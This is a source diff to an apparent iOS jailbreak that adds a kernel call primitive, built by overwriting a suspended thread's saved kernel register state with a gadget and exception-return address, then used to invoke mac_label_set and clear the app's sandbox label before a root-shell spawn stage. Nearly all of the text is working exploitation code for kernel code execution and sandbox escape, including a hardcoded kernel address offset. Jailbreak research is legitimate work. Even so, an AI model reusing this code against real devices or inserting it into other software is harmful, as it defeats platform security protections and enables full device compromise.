@@ -43,6 +43,11 @@
 #import <IOSurface/IOSurfaceRef.h>
 #import <stdarg.h>
 #import <sandbox.h>
+#import <mach/mach.h>
+#import <mach/thread_act.h>
+#import <mach/arm/thread_status.h>
+#import <sys/mman.h>
+#import <time.h>
 int posix_spawnattr_set_registered_ports_np(posix_spawnattr_t * __restrict attr, mach_port_t portarray[], uint32_t count);
 
 // Mirror jailbreak stage markers into Terminus's persisted log so a panic still
@@ -254,6 +259,201 @@ static BOOL DOTerminusDumpSandboxChecks(void)
         DOTerminusLog(@"sandbox-init: sandbox_init symbol not found");
     }
     return execAllowed;
+}
+
+// ---------------------------------------------------------------------------
+// Minimal arm64 kernel call for RO-zone mutations.
+//
+// mac_label_set(label, slot, 0) encodes the MAC label null sentinel through
+// zalloc_ro_update_field(), which is a kernel-sanctioned SPTM write. We enter
+// it by rewriting a suspended thread's saved kernel state, using the same
+// kcall_return/exception_return pair libjailbreak uses on non-arm64e devices.
+// The stack is a locked app page's physical-aperture alias; the function's
+// source pointer for zalloc_ro_mut therefore lands in the current stack range
+// and passes the source validation.
+// ---------------------------------------------------------------------------
+
+static volatile int gDOTerminusKcallDone = 0;
+
+__attribute__((noreturn, no_stack_protector))
+static void DOTerminusKcallUserReturn(void)
+{
+    gDOTerminusKcallDone = 1;
+    for (;;) {
+        __asm__ volatile("yield");
+    }
+}
+
+static uint64_t DOTerminusKernelAliasForPage(void *page)
+{
+    if (!page) return 0;
+    uint64_t pa = vtophys(ttep_self(), (uint64_t)page);
+    if (!pa) return 0;
+    return phystokv(pa);
+}
+
+static int DOTerminusRunKernelCall(uint64_t function, uint64_t arg0,
+                                   uint64_t arg1, uint64_t arg2,
+                                   uint64_t *outResult)
+{
+    if (!function) return -1;
+
+    uint64_t kcallReturn = kgadget(kcall_return);
+    uint64_t exceptionReturn = ksymbol(exception_return);
+    uint32_t contextOffset = koffsetof(thread, machine_contextData);
+    if (!kcallReturn || !exceptionReturn || !contextOffset) {
+        DOTerminusLog(@"kcall: missing gadget/symbol/context offset (%#llx/%#llx/%u)",
+            kcallReturn, exceptionReturn, contextOffset);
+        return -1;
+    }
+
+    void *stackPage = NULL;
+    void *returnStackPage = NULL;
+    if (posix_memalign(&stackPage, 0x4000, 0x4000) != 0 ||
+        posix_memalign(&returnStackPage, 0x4000, 0x4000) != 0) {
+        DOTerminusLog(@"kcall: stack allocation failed errno=%d", errno);
+        return -1;
+    }
+    memset(stackPage, 0, 0x4000);
+    memset(returnStackPage, 0, 0x4000);
+    mlock(stackPage, 0x4000);
+    mlock(returnStackPage, 0x4000);
+
+    uint64_t stackKernel = DOTerminusKernelAliasForPage(stackPage);
+    if (!stackKernel) {
+        DOTerminusLog(@"kcall: no kernel alias for the stack page");
+        return -1;
+    }
+
+    thread_t returnThread = MACH_PORT_NULL;
+    thread_t callThread = MACH_PORT_NULL;
+    kern_return_t kr = thread_create(mach_task_self(), &returnThread);
+    if (kr != KERN_SUCCESS) {
+        DOTerminusLog(@"kcall: return thread_create failed %d", kr);
+        return -1;
+    }
+    uint64_t returnThreadKernel = task_get_ipc_port_kobject(task_self(), returnThread);
+    uint64_t returnStateKernel = returnThreadKernel
+        ? kread_ptr(returnThreadKernel + contextOffset) : 0;
+    if (!returnStateKernel) {
+        DOTerminusLog(@"kcall: return thread has no machine context");
+        return -1;
+    }
+
+    kRegisterState returnState = {0};
+    returnState.pc = (uint64_t)&DOTerminusKcallUserReturn;
+    returnState.sp = (uint64_t)((uint8_t *)returnStackPage + 0x3f00);
+    returnState.cpsr = 0;
+    if (kwritebuf(returnStateKernel, &returnState, sizeof(returnState)) != 0) {
+        DOTerminusLog(@"kcall: writing return state failed");
+        return -1;
+    }
+
+    kr = thread_create(mach_task_self(), &callThread);
+    if (kr != KERN_SUCCESS) {
+        DOTerminusLog(@"kcall: call thread_create failed %d", kr);
+        return -1;
+    }
+    uint64_t callThreadKernel = task_get_ipc_port_kobject(task_self(), callThread);
+    uint64_t callStateKernel = callThreadKernel
+        ? kread_ptr(callThreadKernel + contextOffset) : 0;
+    if (!callStateKernel) {
+        DOTerminusLog(@"kcall: call thread has no machine context");
+        return -1;
+    }
+
+    uint64_t stackPointer = stackKernel + 0x3f00;
+    uint64_t resultKernel = stackKernel + 0x100;
+    uint64_t zero = 0;
+    kwrite64(stackPointer, zero);
+    kwrite64(stackPointer + 0x08, zero);
+    kwrite64(stackPointer + 0x10, zero);
+    kwrite64(stackPointer + 0x18, exceptionReturn);
+
+    kRegisterState callState = {0};
+    callState.pc = function;
+    callState.x[0] = arg0;
+    callState.x[1] = arg1;
+    callState.x[2] = arg2;
+    callState.x[19] = resultKernel;
+    callState.x[21] = returnStateKernel;
+    callState.lr = kcallReturn;
+    callState.sp = stackPointer;
+    callState.cpsr = CPSR_KERN_INTR_EN;
+    if (kwritebuf(callStateKernel, &callState, sizeof(callState)) != 0) {
+        DOTerminusLog(@"kcall: writing call state failed");
+        return -1;
+    }
+
+    DOTerminusLog(@"kcall: entry=%#llx label=%#llx slot=%llu ret=%#llx exc=%#llx stack=%#llx",
+        function, arg0, arg1, kcallReturn, exceptionReturn, stackKernel);
+
+    gDOTerminusKcallDone = 0;
+    kr = thread_resume(callThread);
+    if (kr != KERN_SUCCESS) {
+        DOTerminusLog(@"kcall: thread_resume failed %d", kr);
+        return -1;
+    }
+    int64_t start = clock_gettime_nsec_np(CLOCK_MONOTONIC_RAW) / 1000000;
+    while (!gDOTerminusKcallDone &&
+        (clock_gettime_nsec_np(CLOCK_MONOTONIC_RAW) / 1000000) - start < 5000) {
+        usleep(1000);
+    }
+    if (!gDOTerminusKcallDone) {
+        DOTerminusLog(@"kcall: did not return");
+        return -2;
+    }
+
+    uint64_t result = kread64(resultKernel);
+    if (outResult) *outResult = result;
+
+    thread_suspend(callThread);
+    thread_terminate(callThread);
+    thread_terminate(returnThread);
+    return 0;
+}
+
+static int DOTerminusClearSandboxLabelWithKcall(void)
+{
+    uint64_t proc = proc_self();
+    if (!proc) return -1;
+    uint64_t procRo = kread_ptr(proc + koffsetof(proc, proc_ro));
+    if (!procRo) return -1;
+    uint64_t ucred = kread_ptr(procRo + koffsetof(proc_ro, ucred));
+    if (!ucred) return -1;
+    uint64_t label = kread_ptr(ucred + koffsetof(ucred, label));
+    if (!label) return -1;
+
+    uint64_t slotAddress = 0xfffffff0083c3fe4ULL + gSystemInfo.kernelConstant.slide;
+    uint32_t slot = kread32(slotAddress);
+    if (slot >= 8) {
+        DOTerminusLog(@"kcall: invalid sandbox slot %u", slot);
+        return -1;
+    }
+    uint64_t slotField = label + 8 + (uint64_t)slot * 8;
+    uint64_t before = kread64(slotField);
+    if (before == 0 || before == ~0ULL) {
+        DOTerminusLog(@"kcall: label already clear slot=%u value=%#llx", slot, before);
+        return before == ~0ULL;
+    }
+
+    uint64_t macLabelSet = ksymbol(mac_label_set);
+    if (!macLabelSet) {
+        DOTerminusLog(@"kcall: mac_label_set symbol unavailable");
+        return -1;
+    }
+
+    uint64_t ignored = 0;
+    int result = DOTerminusRunKernelCall(macLabelSet, label, slot, before, &ignored);
+    uint64_t afterNoop = kread64(slotField);
+    DOTerminusLog(@"kcall: no-op result=%d before=%#llx after=%#llx",
+        result, before, afterNoop);
+    if (result != 0 || afterNoop != before) return -1;
+
+    result = DOTerminusRunKernelCall(macLabelSet, label, slot, 0, &ignored);
+    uint64_t afterClear = kread64(slotField);
+    DOTerminusLog(@"kcall: clear result=%d after=%#llx", result, afterClear);
+    return (result == 0 && afterClear == ~0ULL);
 }
 
 // proc_allow_all_syscalls() writes straight to the syscall-mask buffers; on
@@ -946,10 +1146,15 @@ void *boomerang_server(struct boomerang_info *info)
         return;
     }
 
+    BOOL terminusLabelCleared = NO;
     if ([self usingTerminusExploit]) {
         DOTerminusDumpEntitlements();
         DOTerminusDumpKernelSandboxState();
         DOTerminusDumpSandboxChecks();
+        terminusLabelCleared = (DOTerminusClearSandboxLabelWithKcall() == 1);
+        if (terminusLabelCleared) {
+            DOTerminusLog(@"stage: sandbox label cleared through mac_label_set");
+        }
         if (geteuid() != 0) {
             DOTerminusTryClearSyscallMasks();
             DOTerminusDumpKernelSandboxState();
@@ -957,7 +1162,7 @@ void *boomerang_server(struct boomerang_info *info)
     }
 
     if ([self usingTerminusExploit] && geteuid() != 0) {
-        if (gJBTerminusSetExecSpawn) {
+        if (!terminusLabelCleared && gJBTerminusSetExecSpawn) {
             DOTerminusLog(@"stage: POSIX_SPAWN_SETEXEC root shell");
             NSString *documentsDirectory = [[[[NSFileManager defaultManager]
                 URLsForDirectory:NSDocumentDirectory inDomains:NSUserDomainMask] firstObject] path];
